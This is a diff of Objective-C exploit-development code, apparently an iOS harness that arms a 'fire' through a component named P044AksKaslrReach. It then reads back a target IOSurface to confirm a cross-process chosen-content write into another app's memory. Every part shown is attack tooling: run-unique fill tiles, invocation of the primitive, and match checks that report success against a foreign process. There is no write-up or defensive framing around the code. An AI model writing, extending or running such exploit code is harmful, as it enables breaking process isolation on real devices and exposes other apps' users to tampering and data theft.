@@ -44,7 +44,7 @@
 #import <string.h>
 #import <unistd.h>
 
-#define P188_BUILD @"p188-auto-cross-fire-v1"
+#define P188_BUILD @"p188-auto-cross-fire-v2-runfill"
 #define P188_SWEEP_MAX 4096
 
 typedef void *(*p188_create_t)(CFDictionaryRef);
@@ -98,6 +98,19 @@ static int p188_is_holder_marker(const uint16_t *w, int n) {
         L(@"[-] IOSurface symbols unresolved -- tap void");
         if (fd >= 0) { fcntl(fd, F_FULLFSYNC); close(fd); }
         return log;
+    }
+
+    /* v2: this tap's run-unique FINITE fp16 fill (the p186 v2 law) + the
+       tiles the copyout model must write back, element i = tile[(i % 127) % 4] */
+    uint16_t tile[4] = {0, 0, 0, 0};
+    {
+        int nTile = 0;
+        while (nTile < 4) {
+            uint16_t v = (uint16_t)(0x3C00u | (arc4random() & 0x03FFu));
+            int dup = 0;
+            for (int k = 0; k < nTile; k++) if (tile[k] == v) dup = 1;
+            if (!dup) tile[nTile++] = v;
+        }
     }
 
     /* ── ROUTE A: the marker scan ── */
@@ -182,14 +195,14 @@ static int p188_is_holder_marker(const uint16_t *w, int n) {
             writeToFile:r atomically:YES encoding:NSUTF8StringEncoding error:NULL];
         NSMutableString *zebra = [NSMutableString string];
         for (int i = 0; i < 127; i++)
-            [zebra appendFormat:@"%@%@", (i ? @"," : @""),
-             (i & 1) ? @"0000" : @"ffff"];
+            [zebra appendFormat:@"%@%04x", (i ? @"," : @""), tile[i & 3]];
         [zebra writeToFile:f atomically:YES encoding:NSUTF8StringEncoding error:NULL];
         L([NSString stringWithFormat:@"[arm] p044_target.txt=%u", target]);
-        L(@"[arm] model=XVRC27_127in_copyout req_in=127 fill=zebra(ffff/0000)");
-        L(@"[arm] the zebra is DELIBERATELY not the holder's 3c00/4000: any");
-        L(@"[arm] landed fc00/0000 words in the OBSERVE diff are unmistakably");
-        L(@"[arm] the FIRE's, not the holder's own marker.");
+        L([NSString stringWithFormat:
+            @"[arm] model=XVRC27_127in_copyout req_in=127 fill=RUN-UNIQUE "
+            @"%04x,%04x,%04x,%04x", tile[0], tile[1], tile[2], tile[3]]);
+        L(@"[arm] the tiles differ from the holder's 3c00/4000 marker and from");
+        L(@"[arm] every earlier tap: only THIS fire can put them on the target.");
         L(@"[arm] invoking the P044 fire NOW...");
     }
     NSString *p044log = [P044AksKaslrReach tap];
@@ -200,10 +213,50 @@ static int p188_is_holder_marker(const uint16_t *w, int n) {
     L(@"");
     L(@"=== VERDICT ===");
     L([NSString stringWithFormat:
-       @"[p188] marker-resolved=%d target=%u. NOW: in the MAIN APP tap "
-       @"p187 again (OBSERVE). Foreign fc00/0000 words in the diff = THE "
-       @"CROSS-PROCESS CHOSEN-CONTENT WRITE receipt. NEVER hasKread.",
-       markerHits, target]);
+        @"[p188] marker-resolved=%d target=%u. The structure match below is "
+        @"the receipt; NEVER hasKread.", markerHits, target]);
+    {
+        IOSurfaceRef f = sfLookup(target);
+        if (!f) {
+            L([NSString stringWithFormat:
+                @"[p188] sid=%u no longer resolves after the fire -- no match check",
+                target]);
+        } else {
+            uint16_t got[256];
+            int locked = 0, matched = 0;
+            memset(got, 0, sizeof got);
+            if (sfLock(f, 1, NULL) == 0) {
+                memcpy(got, sfBase(f), sizeof got);
+                sfLock(f, 0, NULL);
+                locked = 1;
+            }
+            CFRelease(f);
+            if (!locked) {
+                L(@"[p188] target lock failed -- no match check");
+            } else {
+                for (int i = 0; i < 256; i++)
+                    if (got[i] == tile[i % 127 % 4]) matched++;
+                NSMutableString *w = [NSMutableString string];
+                for (int i = 0; i < 8; i++)
+                    [w appendFormat:@"%@%04x", (i ? @" " : @""), got[i]];
+                L([NSString stringWithFormat:@"[p188] post-fire first 8 fp16: %@", w]);
+                L([NSString stringWithFormat:
+                    @"[p188] STRUCTURE MATCH: %d/256 elements carry this tap's tiles",
+                    matched]);
+                if (matched == 256 && markerHits > 0)
+                    L(@"[p188] *** CROSS-PROCESS CHOSEN-CONTENT WRITE: 256/256 in the "
+                        "OTHER APP's held surface ***");
+                else if (matched == 256)
+                    L(@"[p188] *** CHOSEN-CONTENT WRITE 256/256 -- but the target was "
+                        "not marker-resolved, so its owner is not proven foreign ***");
+                else if (matched > 0)
+                    L(@"[p188] PARTIAL match -- inspect before claiming");
+                else
+                    L(@"[p188] NO MATCH -- this fire's tiles are not on the target");
+            }
+        }
+    }
+
     if (fd >= 0) { fcntl(fd, F_FULLFSYNC); close(fd); }
     return log;
 }
